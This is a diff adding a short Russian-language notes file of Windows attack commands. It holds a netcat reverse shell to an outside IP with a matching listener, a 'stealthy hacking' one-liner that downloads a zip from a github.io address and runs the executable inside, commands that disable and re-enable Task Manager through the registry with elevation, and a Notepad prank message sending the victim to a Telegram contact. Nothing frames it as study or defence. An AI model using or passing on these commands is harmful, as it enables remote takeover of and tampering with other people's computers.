@@ -1,0 +1,20 @@
+nc.exe 26.167.226.193 9001 -e cmd.exe
+подключение к главноему через радмин впн 
+
+ждёт запроса
+nc -lvnp 9001
+
+
+для взлома безпалевного 
+curl -s -o down.zip https://downwsw.github.io/downs/down.zip && powershell -Command "Expand-Archive -Force -Path down.zip -DestinationPath ." && cd netcat-1.11 && start.exe
+
+выключение диспетчера задачь 
+echo reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\System /v DisableTaskMgr /t REG_DWORD /d 1 /f > "%USERPROFILE%\Desktop\disable_taskmgr.bat" && powershell -Command "Start-Process cmd -ArgumentList '/c %USERPROFILE%\Desktop\disable_taskmgr.bat' -Verb RunAs"
+
+
+включение обратно
+echo reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\System /v DisableTaskMgr /t REG_DWORD /d 0 /f > "%USERPROFILE%\Desktop\disable_taskmgr.bat" && powershell -Command "Start-Process cmd -ArgumentList '/c %USERPROFILE%\Desktop\disable_taskmgr.bat' -Verb RunAs"
+
+
+написать в нотпаде 
+cmd /U /C "echo Прив зайди в наш лс в тг (это артём) :3 > %temp%\note.txt" && notepad %temp%\note.txt
